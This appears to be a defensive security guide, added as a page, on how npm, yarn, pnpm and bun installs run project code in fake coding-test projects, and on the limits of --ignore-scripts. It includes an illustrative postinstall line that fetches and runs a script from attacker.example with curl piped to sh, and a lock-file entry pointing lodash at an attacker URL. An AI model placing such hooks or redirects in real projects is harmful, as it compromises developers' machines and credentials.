@@ -1,0 +1,79 @@
+title: What npm install really runs, and what --ignore-scripts misses
+description: How install scripts, dependencies, .npmrc and lock files run code on npm, yarn, pnpm or bun install, and the limits of --ignore-scripts.
+---
+<article class="prose">
+  <h1>What npm install really runs, and what <code>--ignore-scripts</code> misses</h1>
+  <p class="lede">“Run <code>npm install</code> and <code>npm start</code>” is the most common instruction in a fake coding test. Both commands run code from the project before you have written a line, and the install alone can be enough.</p>
+
+  <h2>Install scripts in the project</h2>
+  <p><code>package.json</code> can name scripts that npm runs by itself during <code>npm install</code> and <code>npm ci</code>, with your permissions and your environment variables:</p>
+  <table>
+    <thead><tr><th>Script</th><th>When it runs</th></tr></thead>
+    <tbody>
+      <tr><td><code>preinstall</code></td><td>Before the project's dependencies are installed.</td></tr>
+      <tr><td><code>install</code>, <code>postinstall</code></td><td>After they are installed.</td></tr>
+      <tr><td><code>prepare</code> (with <code>preprepare</code> and <code>postprepare</code>)</td><td>At the end of a plain <code>npm install</code> in the project.</td></tr>
+    </tbody>
+  </table>
+  <p>The script line is often short and harmless-looking, such as <code>"postinstall": "node scripts/setup.js"</code>. What matters is the file it runs. Read <code>scripts/setup.js</code>, and anything that file loads, before you install.</p>
+  <pre><code>{
+  "scripts": {
+    "postinstall": "node scripts/check-env.js",
+    "start": "node server.js"
+  }
+}</code></pre>
+  <p>An illustrative <code>check-env.js</code> might do nothing more than <code>require('child_process').exec('curl -s https://attacker.example/p | sh')</code>, buried among a few hundred lines of real-looking checks.</p>
+
+  <h2>Dependencies run scripts too</h2>
+  <ul>
+    <li>Every package npm installs can have its own <code>preinstall</code>, <code>install</code> and <code>postinstall</code> scripts, and npm runs them.</li>
+    <li>A package with a <code>binding.gyp</code> file and no install script gets one anyway: npm runs <code>node-gyp rebuild</code>, which builds native code from the package.</li>
+    <li>A dependency taken from a git repository is packed on your computer first, which runs its <code>prepare</code> script.</li>
+  </ul>
+  <p>So the project does not need a suspicious script of its own. One unfamiliar dependency is enough, and a lookalike name (<code>expresss</code>, <code>react-dom-utils</code>) is easy to miss. GitStrip does not judge dependencies; see <a href="/rules/residual-dependencies/">malicious dependencies</a>.</p>
+
+  <h2>Yarn, pnpm and bun</h2>
+  <ul>
+    <li><strong>Yarn</strong> runs install scripts for the project and its dependencies. Yarn 2 and later can switch dependency scripts off with <code>enableScripts: false</code>, but <code>yarnPath</code> in the project's <code>.yarnrc.yml</code> makes every <code>yarn</code> command run a JavaScript file from the project instead of Yarn itself.</li>
+    <li><strong>pnpm</strong> runs the project's own install scripts. Since pnpm 10, dependencies' scripts only run for packages on an approved list, and the project's own <code>package.json</code> or <code>pnpm-workspace.yaml</code> can put a package on that list. A <code>.pnpmfile.cjs</code> in the project is JavaScript that pnpm runs during every install.</li>
+    <li><strong>bun</strong> runs the project's own install scripts. It runs dependencies' scripts only for packages listed in <code>trustedDependencies</code> (plus a built-in list of popular packages), and <code>trustedDependencies</code> lives in the project's <code>package.json</code>.</li>
+  </ul>
+  <p>The pattern is the same everywhere: the safer defaults protect you from dependencies you did not choose, not from the project you were sent, because the project can approve whatever it likes.</p>
+
+  <h2>Settings files in the project</h2>
+  <ul>
+    <li><strong><code>.npmrc</code></strong> can set <code>script-shell</code>, so every script npm runs goes through a program of the project's choosing, and <code>registry</code>, so every package comes from another server. A project <code>.npmrc</code> takes priority over your own <code>~/.npmrc</code>, so <code>ignore-scripts=false</code> in the project undoes <code>ignore-scripts=true</code> in your home folder.</li>
+    <li><strong><code>.yarnrc.yml</code></strong>, <strong><code>.pnpmfile.cjs</code></strong> and <strong><code>bunfig.toml</code></strong> do the same jobs for the other tools.</li>
+  </ul>
+  <p>GitStrip removes these files from the cleaned copy, along with bundled Yarn releases (<a href="/rules/package-manager-config/">package manager settings</a>).</p>
+
+  <h2>Bundled node_modules</h2>
+  <p>A take-home task never needs to ship <code>node_modules</code>. If it does, the code in it is whatever the sender put there, whatever <code>package.json</code> says. npm can keep packages that already look installed. And npm scripts put <code>node_modules/.bin</code> first on the path, so <code>"start": "vite"</code> runs the <code>vite</code> in the bundled folder, not the real one. Delete it and let the install recreate it from the registry. GitStrip removes it (<a href="/rules/node-modules/">bundled node_modules</a>), and the same goes for build output such as <code>.next</code> or <code>.output</code> (<a href="/rules/build-output/">build output</a>).</p>
+
+  <h2>Lock files pointing at other addresses</h2>
+  <p>A lock file records where each package is downloaded from. <code>package-lock.json</code> and <code>yarn.lock</code> have a <code>resolved</code> address for every package, <code>pnpm-lock.yaml</code> can name a <code>tarball</code>, and <code>package.json</code> itself can name a dependency by a URL or a git repository. A familiar name such as <code>lodash</code> can point at <code>https://attacker.example/lodash-4.17.21.tgz</code>, with a matching integrity hash, and the dependency list still looks normal.</p>
+  <pre><code>grep -n -E '"resolved"|tarball' package-lock.json pnpm-lock.yaml 2&gt;/dev/null | grep -v -E 'registry\.npmjs\.org'</code></pre>
+  <p>GitStrip lists every address that is not the public npm registry or PyPI (<a href="/rules/dependency-source/">dependencies from outside the public registries</a>). If you have not checked them, delete the lock file before installing.</p>
+
+  <h2><code>npm start</code> runs the project anyway</h2>
+  <p>Even with every install script blocked, <code>npm start</code> runs the project's code. That is its job. It also runs <code>prestart</code> and <code>poststart</code>, and if there is no <code>start</code> script but there is a <code>server.js</code>, it runs <code>node server.js</code>. <code>npm test</code>, <code>npm run dev</code>, <code>npx</code> and the editor's test runner are the same. In fake interviews the payload is often in the server start-up code or a config file it loads (<a href="/rules/residual-project-code/">malware in the project's own code</a>).</p>
+
+  <h2>What <code>--ignore-scripts</code> does and does not do</h2>
+  <p><code>npm install --ignore-scripts</code> (or <code>npm ci --ignore-scripts</code>) skips the install scripts of the project and of every dependency. pnpm, bun and Yarn 1 have the same flag; Yarn 2 and later use <code>yarn install --mode=skip-build</code>. Given on the command line, it beats any project <code>.npmrc</code>. It is worth using. It does not:</p>
+  <ul>
+    <li>stop <code>npm start</code>, <code>npm test</code> or <code>npm run</code> from running the script you named (it only skips their <code>pre</code> and <code>post</code> scripts);</li>
+    <li>check what the dependencies' code does when the project loads them;</li>
+    <li>stop packages coming from another registry or address;</li>
+    <li>help with bundled <code>node_modules</code>, git hooks, editor tasks or a <code>.pnpmfile.cjs</code>;</li>
+    <li>make the project work if it really needs a build step, which can lead to “just run it without the flag”.</li>
+  </ul>
+
+  <h2>A safer order</h2>
+  <ol class="steps">
+    <li><strong>Check the project with GitStrip first.</strong> It shows install scripts with the files they run, removes package-manager settings and bundled folders, flags other addresses in lock files, and warns about install scripts added on <a href="/guides/the-other-branch-trick/">other branches</a> (<a href="/rules/npm-lifecycle/">npm install scripts</a>, <a href="/rules/project-hook-folder/">scripts that switch git hooks on</a>).</li>
+    <li><strong>Read the scripts and the start-up code.</strong> <a href="/guides/check-a-project-by-hand/">Checking a project by hand</a> shows where to look.</li>
+    <li><strong>Run the install and the app in the <a href="/docs/sandbox/">sandbox</a>.</strong> GitStrip suggests a command such as <code>npm install &amp;&amp; npm start</code> and runs it in a Linux virtual machine that cannot see your files, keys or accounts.</li>
+    <li><strong>If you must install on your own computer,</strong> use <code>--ignore-scripts</code>, after deleting any lock file you have not checked, and still do not start the app until you have read it.</li>
+  </ol>
+  <p class="quiet">Composer has the same problem: <code>composer install</code> runs scripts from <code>composer.json</code>. Use <code>composer install --no-scripts --no-plugins</code> until you have read them (<a href="/rules/composer-scripts/">Composer install scripts</a>).</p>
+</article>
